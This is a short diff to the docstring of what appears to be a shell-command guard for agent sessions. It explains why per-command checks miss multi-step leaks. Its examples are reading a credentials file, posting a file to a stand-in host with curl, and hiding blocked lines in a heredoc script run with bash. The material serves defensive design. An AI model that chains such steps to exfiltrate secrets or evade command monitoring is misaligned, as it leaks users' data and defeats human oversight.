@@ -1,6 +1,6 @@
 """Order-aware Bash rules: what this session did before decides what a command means.
 
-The Bash check reads one command at a time, so `cat config/secrets.yml` and `curl -d @out.txt https://x` both
+The Bash check reads one command at a time, so `cat config/credentials.yml` and `curl -d @out.txt https://x` both
 pass: each is ordinary on its own. One after the other in the same session they are a leak. Likewise a script
 written with a heredoc holds lines that haetae stops when they are typed, and `bash x.sh` runs them unseen.
 
